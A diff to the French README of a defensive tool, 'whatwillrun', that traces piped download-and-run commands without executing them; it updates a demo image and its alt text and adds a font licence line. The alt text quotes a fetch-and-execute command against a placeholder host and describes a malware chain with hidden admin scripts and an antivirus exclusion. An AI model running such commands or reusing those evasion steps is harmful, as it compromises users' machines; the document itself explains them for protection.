@@ -4,7 +4,10 @@
 
 [English](README.md) · Français
 
-<img src="docs/demo.fr.svg" width="100%" alt="whatwillrun lit la commande irm https://setup.example/ps | iex. Il montre sept étapes : votre commande, un script PowerShell, un script caché à l'intérieur, update.ps1 lancé en administrateur dans une fenêtre cachée, un autre script caché, et deux programmes inconnus de VirusTotal. La réponse est STOP, avec quatre raisons.">
+<picture>
+  <source media="(max-width: 600px)" srcset="docs/demo-phone.fr.svg">
+  <img src="docs/demo.fr.svg" width="100%" alt="La caméra tombe dans la commande irm https://setup.example/ps | iex. Dans l'adresse se trouve un script PowerShell chiffré, qui en cache un deuxième, qui lance update.ps1 en administrateur dans une fenêtre cachée. Ce script est chiffré lui aussi : il demande à l'antivirus d'ignorer un dossier et y ouvre 1.exe, un programme inconnu de VirusTotal. Un panneau STOP couvre l'écran, puis les sept étapes et les quatre raisons s'affichent.">
+</picture>
 
 `irm … | iex` et `curl … | sh` lancent une page que vous n'avez pas vue. Souvent, cette page va chercher un autre script, qui va chercher un programme. whatwillrun suit toute la chaîne sans rien lancer, montre chaque étape et d'où elle vient, puis donne une réponse parmi trois.
 
@@ -159,4 +162,4 @@ J'en cherchais un qui accepte n'importe quelle commande et la suive jusqu'au bou
 
 Une réponse fausse est ce que vous pouvez m'envoyer de plus utile : [ouvrez un ticket](https://github.com/a12-shift/whatwillrun/issues/new/choose) avec la commande. [CONTRIBUTING.md](CONTRIBUTING.md) explique comment le code est rangé. Pour une façon de tromper l'outil, voyez [SECURITY.md](SECURITY.md).
 
-[MIT](LICENSE)
+[MIT](LICENSE). Les images utilisent la police JetBrains Mono, sous [Open Font License](docs/font-license.txt).
